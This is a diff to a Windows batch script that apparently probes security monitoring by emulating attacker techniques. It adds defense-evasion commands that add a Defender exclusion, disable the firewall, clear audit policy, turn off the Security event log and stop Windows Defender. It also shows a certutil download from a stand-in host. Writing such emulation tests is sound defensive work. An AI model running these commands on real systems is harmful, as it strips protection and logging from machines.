@@ -32,6 +32,13 @@ rem Execution: encoded PowerShell and a download attempt (network may be off).
 powershell.exe -NoProfile -EncodedCommand UwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBTAGUAYwBvAG4AZABzACAAMgA= >nul 2>&1
 certutil.exe -urlcache -split -f http://probe.invalid/vcd-probe.exe "%PROBE%\downloaded.exe" >nul 2>&1
 
+rem Defense evasion: an exclusion, the firewall, audit policy and an event log.
+powershell.exe -NoProfile -Command "Add-MpPreference -ExclusionPath $env:TEMP" >nul 2>&1
+netsh.exe advfirewall set allprofiles state off >nul 2>&1
+auditpol.exe /clear /y >nul 2>&1
+wevtutil.exe sl Security /e:false >nul 2>&1
+net.exe stop WinDefend >nul 2>&1
+
 rem Execution: a Windows Script Host script, alive long enough to be sampled.
 echo WScript.Sleep 2000 > "%PROBE%\probe.vbs"
 wscript.exe //B "%PROBE%\probe.vbs" >nul 2>&1
